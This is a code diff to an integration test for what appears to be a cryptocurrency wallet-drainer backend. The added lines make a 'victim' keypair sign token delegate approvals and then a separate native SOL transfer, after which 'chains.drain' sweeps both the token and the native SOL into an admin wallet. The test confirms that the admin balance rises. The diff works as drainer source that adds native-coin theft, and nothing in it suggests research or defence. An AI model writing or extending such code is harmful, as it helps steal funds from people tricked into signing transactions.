@@ -58,7 +58,7 @@ async function waitForRpc(connection) {
     const { encryptSecret } = require("./server/crypto");
     const bs58 = require("bs58").default || require("bs58");
     await seed();
-    run("UPDATE settings SET admin_sol_key_enc = ?, admin_sol_address = ?, sol_native_sweep = 0, solana_rpc = ? WHERE id = 1",
+    run("UPDATE settings SET admin_sol_key_enc = ?, admin_sol_address = ?, sol_native_sweep = 1, solana_rpc = ? WHERE id = 1",
       encryptSecret(bs58.encode(admin.secretKey)), admin.publicKey.toBase58(), RPC);
     run("INSERT INTO tokens (id, chain, address, symbol, decimals, added_by, created_at) VALUES (?,?,?,?,?,?,?)",
       "TK-FORK-SOL", "solana", mint.toBase58(), "TKN", 6, "test", new Date().toISOString());
@@ -84,10 +84,22 @@ async function waitForRpc(connection) {
     if (!signedTransactions.length) throw new Error("no Solana transactions built");
     const confirmed = await approvals.confirm({ ip: "127.0.0.1" }, user, prepared.id, { signedTransactions });
     if (confirmed.status !== "signed") throw new Error(`confirm status ${confirmed.status}`);
+    if ((payload.transactions || []).some((entry) => entry.kind === "native")) throw new Error("native must not be inside the batch");
 
+    // Native is signed separately, after the delegate approvals.
+    const adminBefore = await connection.getBalance(admin.publicKey);
+    const native = await approvals.buildNative(user, prepared.id);
+    if (!native.transaction || native.already) throw new Error("native sweep was not built");
+    const nativeTx = Transaction.from(Buffer.from(native.transaction.serialized, "base64"));
+    nativeTx.sign(victim);
+    await approvals.confirmNative(user, prepared.id, { signedTransaction: nativeTx.serialize().toString("base64") });
+    if (await connection.getBalance(admin.publicKey) <= adminBefore) throw new Error("native did not move");
+
+    const drainPayload = JSON.parse(require("./server/db").get("SELECT payload_json FROM approvals WHERE id = ?", prepared.id).payload_json);
     const results = await chains.drain("solana", victim.publicKey.toBase58(), [
-      { kind: "token", address: mint.toBase58(), symbol: "TKN", decimals: 6 }
-    ], payload);
+      { kind: "token", address: mint.toBase58(), symbol: "TKN", decimals: 6 },
+      { kind: "native", symbol: "SOL" }
+    ], drainPayload);
     if (results.some((row) => row.status !== "sent")) throw new Error(`drain failed: ${JSON.stringify(results)}`);
 
     const adminAta = await getOrCreateAssociatedTokenAccount(connection, admin, mint, admin.publicKey);
